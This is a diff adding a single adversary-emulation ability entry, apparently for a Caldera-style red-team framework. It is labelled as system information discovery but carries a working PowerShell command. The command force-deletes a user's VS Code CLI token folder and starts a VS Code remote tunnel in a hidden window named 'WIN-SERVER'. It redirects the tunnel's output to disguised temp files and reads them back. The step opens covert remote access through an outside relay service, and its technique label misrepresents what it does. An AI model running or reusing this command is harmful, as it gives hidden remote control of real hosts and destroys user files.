@@ -1,0 +1,22 @@
+- tactic: discovery
+  technique:
+    attack_id: T1082
+    name: System Information Discovery
+  name: tmp-ch-restart
+  description: tmp
+  executors:
+  - name: psh
+    platform: windows
+    command: Write-Output "=== cli dir before ==="; Get-ChildItem "C:\Users\nguyenvana\.vscode\cli"
+      -Force -ErrorAction SilentlyContinue | ForEach-Object { Write-Output "$($_.Name)"
+      }; Remove-Item "C:\Users\nguyenvana\.vscode\cli" -Recurse -Force -ErrorAction
+      SilentlyContinue; Write-Output "removed token dir"; $exe="C:\Users\Administrator\AppData\Local\Programs\Microsoft
+      VS Code\bin\code-tunnel.exe"; Start-Process -FilePath $exe -ArgumentList 'tunnel','--accept-server-license-terms','--name','WIN-SERVER'
+      -RedirectStandardOutput "C:\Windows\Temp\temp.dat" -RedirectStandardError "C:\Windows\Temp\temp_err.dat"
+      -WindowStyle Hidden; Write-Output "tunnel started"; Start-Sleep -Seconds 22;
+      Write-Output "=== temp.dat ==="; Get-Content "C:\Windows\Temp\temp.dat" -ErrorAction
+      SilentlyContinue; Write-Output "=== temp_err.dat ==="; Get-Content "C:\Windows\Temp\temp_err.dat"
+      -ErrorAction SilentlyContinue; Write-Output "=== procs ==="; Get-CimInstance
+      Win32_Process | Where-Object {$_.Name -match 'code-tunnel'} | ForEach-Object
+      { Write-Output "$($_.ProcessId) $($_.Name)" }
+  id: 00000000-0000-4000-8000-0000000000ac
